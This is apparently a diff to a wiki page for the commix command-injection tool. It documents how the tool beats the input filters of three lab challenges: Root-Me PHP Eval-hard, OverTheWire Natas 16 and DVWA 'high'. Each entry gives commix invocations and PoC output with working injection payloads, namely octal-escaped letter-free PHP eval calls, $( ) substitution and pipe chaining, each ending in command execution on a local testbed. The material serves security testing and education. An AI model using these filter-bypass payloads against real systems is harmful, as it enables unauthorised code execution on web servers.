+>   and out-of-band all still depend on a working command substitution and fail cleanly here.
+> - See [Command injection testbeds](Command-injection-testbeds) for the original challenge link.
+
+---
+
+#### 23. [Root-Me: PHP - Eval-hard](https://www.root-me.org/en/Challenges/Web-Server/PHP-Eval-hard)
+
+A `code` parameter is handed straight to `eval()` once `preg_match('/[a-zA-Z]/', $code)` finds nothing
+- rejecting the request outright if it contains **any letter at all**. Digits, `$`, `_`, quotes and
+backticks all pass through untouched.
+
+No existing tamper reached this: every one of them names a function or a keyword somewhere in what it
+writes, and a filter blocking every letter catches the name itself, not just the syntax around it.
+`phpnoletters` reaches PHP's own execution functions a different way - a double-quoted (or backtick)
+string's own `\NNN` octal escapes decode only once `eval()` is already running the code, by which
+point the filter has long since looked at, and passed, four digits and a backslash. `call_user_func`,
+itself spelled the same way, calls the function that name resolves to without ever writing `system` or
+`exec` as literal letters. `print` and `eval` are language constructs rather than functions, so nothing
+dynamic can call them by name either - the wrapper classic.py's payloads put around a result is rebuilt
+through `printf` instead.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/ctf/rootme_eval_hard.php?code=___" --eval=php --tamper=phpnoletters --os-cmd="id"
+```
+
+**PoC (verified against [commix-testbed's own recreation](https://github.com/commixproject/commix-testbed/blob/master/scenarios/ctf/rootme_eval_hard.php)
+of the challenge's filter, the live Root-Me target sitting behind its own anti-automation front
+door):**
+
+```text
+Identified the following injection point with a total of 55 HTTP(S) requests:
+Parameter: code (GET)
+ * Technique: Results-based
+ * Type: Classic code injection
+ * Payload: ___.($_1="\143\141\154\154_\165\163\145\162_\146\165\156\143")&&$_1("\160\162\151\156\164\146","\045\163",`\145\143\150\157 \120\114\125\113\110\123`.`\145\143\150\157 $((68+43))`.`\145\143\150\157 \120\114\125\113\110\123`.`\145\143\150\157 \120\114\125\113\110\123`);
+
+ * Technique: Boolean-based
+ * Type: Blind code injection
+ * Payload: ___.(([$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\164\162\154\145\156",[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\162\164\162\151\155",`\145\143\150\157 \117\122\125\101\113\105`)][1])][1]==6)?"":9256)
+
+ * Technique: Time-based
+ * Type: Blind code injection
+ * Payload: ___.($_1="\143\141\154\154_\165\163\145\162_\146\165\156\143")&&$_1("\163\154\145\145\160",5*(6==[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\164\162\154\145\156",[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\162\164\162\151\155",`\145\143\150\157 \126\112\123\103\132\101`)][1])][1]))
+
+ * Technique: File-based
+ * Type: Blind code injection
+ * Payload: ___.`\145\143\150\157 \123\107\121\113\116\101 >/\166\141\162/\167\167\167/\150\164\155\154/\123\107\121\113\116\101.\164\170\164`
+[19:50:04] [info] Fetching the target environment.
+Web application technology: 'Apache 2.4.7, PHP 5.5.9'
+Command shell: 'POSIX'
+[19:50:04] [info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+> [!NOTE]
+> - The parameter's placeholder value matters here: a single `_` collides with the `_` that already
+>   separates words throughout the target URL and the session's own temp-file names, corrupting the
+>   splice logic that inserts a payload into them. `___` (three underscores) does not occur anywhere
+>   else in that text, and still reads back as PHP's own "undefined constant, assumed as its own
+>   name" fallback - a bareword built entirely of underscores, with no letter for the filter to catch.
+> - Results-based, boolean-based and time-based all confirm and extract correctly. Boolean-based and
+>   time-based both read a length back through `strlen(rtrim(...))` - a value `call_user_func` has
+>   to answer with exactly, not merely succeed at, since it feeds a comparison rather than running
+>   for its own sake. Hiding it behind `&&` the way an execution function is hidden throws that value
+>   away (`&&` answers only true or false, never either side's own value), silently comparing "did the
+>   call succeed" against every candidate length at once - `[$_1=name,$_1(args)][1]` is used there
+>   instead, an array literal built and indexed so the second element is the call's own answer.
+> - Boolean-based's own false answer is a fixed, letter-free value in place of `exit()` - not a fatal
+>   error where `exit()` would have been, which answers with an HTTP 500 that commix's own request
+>   layer reads as the request having failed, never handing the oracle a page to compare either way.
+> - See [Command injection testbeds](Command-injection-testbeds) for the original challenge link.
+
+---
+
+#### 24. [OverTheWire: Natas Level 16](https://overthewire.org/wargames/natas/natas16.html)
+
+A `needle` parameter is rejected outright by `preg_match('/[;|&`\'"]/', $key)` if it contains a
+semicolon, pipe, ampersand, backtick or either kind of quote. What survives reaches
+`passthru("grep -i \"$key\" dictionary.txt")` - already sitting inside the sink's own double quotes.
+`$`, `(`, `)` and `>` all pass through untouched.
+
+Nothing here needs a tamper: bash expands `$(...)` command substitution inside a double-quoted string
+before the command that string belongs to ever runs, and none of the characters that syntax needs are
+on the blacklist. Searching the dictionary for a command's own output answers nothing directly - a
+random secret is never going to be a dictionary word - but a command that redirects its output to a
+file instead of returning it leaves the substitution empty (an empty search matches most of the
+wordlist, which nothing here reads), while the real answer waits on disk under a name the request
+already knows. That is commix's own results-based/file-based technique already, once the payload
+is wrapped in the one syntax this filter still allows.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/ctf/natas16_dictionary_search.php?needle=___" --prefix='$(' --suffix=')' --technique=f --web-root=/var/www/html/ --os-cmd="id"
+```
+
+**PoC (verified against [commix-testbed's own recreation](https://github.com/commixproject/commix-testbed/blob/master/scenarios/ctf/natas16_dictionary_search.php)
+of the challenge's filter and dictionary, the live Natas target needing credentials from the level
+before it):**
+
+```text
+Identified the following injection point with a total of 8 HTTP(S) requests:
+Parameter: needle (GET)
+ * Technique: File-based
+ * Type: Blind command injection
+[info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+> [!NOTE]
+> - `--technique=f` has to be explicit: left to pick for itself, commix reaches for time-based or
+>   a temp-file-backed variant first, and both of those measure a captured value through `tr`, `awk`
+>   and a re-quoted `echo` - none of which this filter's quote rule survives. Plain file-based writes
+>   straight to a path under `--web-root` and reads it back over HTTP, needing no quote at all.
+> - `--web-root` has to name a path with no character of its own that the target's shell would
+>   choke on - the same rule commix's own payload is built under.
+> - See [Command injection testbeds](Command-injection-testbeds) for the original challenge link.
+
+---
+
+#### 25. [DVWA: Command Injection ("high")](https://github.com/digininja/DVWA)
+
+An `ip` parameter reaches `shell_exec('ping  -c 4 ' . $target)` once a blacklist has stripped
+`` & ; - $ ( ) ` `` , `||` and `| ` (a pipe immediately followed by a space) out of it - by exact
+substring, not by character class, and by silent removal rather than rejecting the request.
+
+The blacklist matches `"| "` as one two-character string, not the pipe on its own - a bare pipe with
+no space right after it, or a newline (never named at all), still chains a second command exactly as
+well as the separators it does block. The harder edge is that `-` and `$` are stripped **everywhere**,
+not just where a separator would sit: `-` breaks `test`'s own `-eq`/`-ne`, which is what commix's
+false-positive check uses to tell a real timing difference from noise, reading `test 20 -eq 20` back
+as `test 20 eq 20` - a syntax error - on every single attempt. `dashlesstest` rewrites that comparison
+as `=`/`!=` instead, which needs no `-` and reads the identical result for the plain, unpadded decimal
+integers commix always compares this way. `$` being blocked the same way rules out every technique
+that reads a command's output back through a captured shell variable; plain file-based writes straight
+to a file and rereads it over HTTP, needing neither character.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/ctf/dvwa_command_injection.php" --data="ip=127.0.0.1" --skip-subst --skip-calc --tamper=dashlesstest --technique=f --web-root=/var/www/html/ --os-cmd="id"
+```
+
+**PoC (verified against [commix-testbed's own recreation](https://github.com/commixproject/commix-testbed/blob/master/scenarios/ctf/dvwa_command_injection.php)
+of DVWA's own "high" security level filter):**
+
+```text
+Identified the following injection point with a total of 94 HTTP(S) requests:
+Parameter: ip (POST)
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: KXQ|echo RSFMOZ >/var/www/html/RSFMOZ.txt|:
+[info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+> [!NOTE]
+> - `--web-root` has to name a path free of every character the blacklist strips - a hyphen
+>   anywhere in that path is removed the same way one in the payload is, corrupting the write target
+>   itself rather than the command run against it.
+> - DVWA's own "low" and "medium" levels need no option here at all: "low" filters nothing, and
+>   "medium" only strips the literal strings `&&` and `;`, leaving a bare `&`, a bare `|` and every
+>   command-substitution syntax untouched.
+> - See [Command injection testbeds](Command-injection-testbeds) for the original challenge link.
+
